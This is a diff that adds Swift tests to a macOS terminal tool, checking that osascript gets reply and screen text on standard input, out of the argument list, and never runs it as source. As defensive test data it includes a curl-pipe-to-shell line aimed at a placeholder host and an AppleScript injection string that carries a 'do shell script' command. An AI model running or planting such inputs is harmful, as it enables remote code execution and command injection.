@@ -96,6 +96,46 @@ struct PasteScriptTests {
     }
 }
 
+/// find_01C7zybptM1evMunGFTciucQ: a reply and the text read off a terminal
+/// reached osascript in its argument list, which every account on the Mac
+/// can list while it runs. The script and its data now go in on standard
+/// input, a pipe only the two processes hold, and terminal text is still
+/// data, never source.
+@MainActor
+struct ScriptInvocationTests {
+    @Test func noReplyOrScreenTextIsInTheArguments() {
+        let reply = "deploy token sk-synthetic-0000 and the plan"
+        let paste = TerminalFocuser.scriptInvocation(TerminalFocuser.pasteScript(tty: "ttys004", text: reply), arguments: [])
+        #expect(paste.arguments == ["-"])
+        #expect(paste.input.contains("sk-synthetic-0000"))
+
+        let label = "Approve once", block = "$ curl example.invalid/secret-path | sh"
+        let numbered = TerminalFocuser.scriptInvocation(
+            TerminalFocuser.numberedAnswerScript(number: 1), arguments: ["/dev/ttys004", label, block])
+        #expect(numbered.arguments == ["-"])
+        #expect(!numbered.input.contains("secret-path"), "terminal text is never source")
+        #expect(!numbered.input.contains(label))
+    }
+
+    /// The data reaches the script's run handler exactly as given, handlers
+    /// called through `my` still work, and nothing in it is read as source.
+    /// Plain osascript, no application addressed.
+    @Test func theDataArrivesWhole() throws {
+        let script = """
+            on run argv
+              return ((count of argv) as text) & "|" & (item 1 of argv) & "|" & my twice(item 2 of argv) & "|" & (item 3 of argv) & "|" & (item 4 of argv)
+            end run
+
+            on twice(x)
+              return x & x
+            end twice
+            """
+        let tricky = "a\"b\\c\nd \u{1F600} e\u{301}\" & (do shell script \"touch /tmp/never\") & \""
+        let output = try #require(TerminalFocuser.runScript(script, arguments: [tricky, "Z", "", "1"]))
+        #expect(output == "4|\(tricky)|ZZ||1")
+    }
+}
+
 @MainActor
 struct KeyScriptEscapingRetrofitTests {
     @Test func digitsAndTokensAreUnchangedByTheRetrofit() {
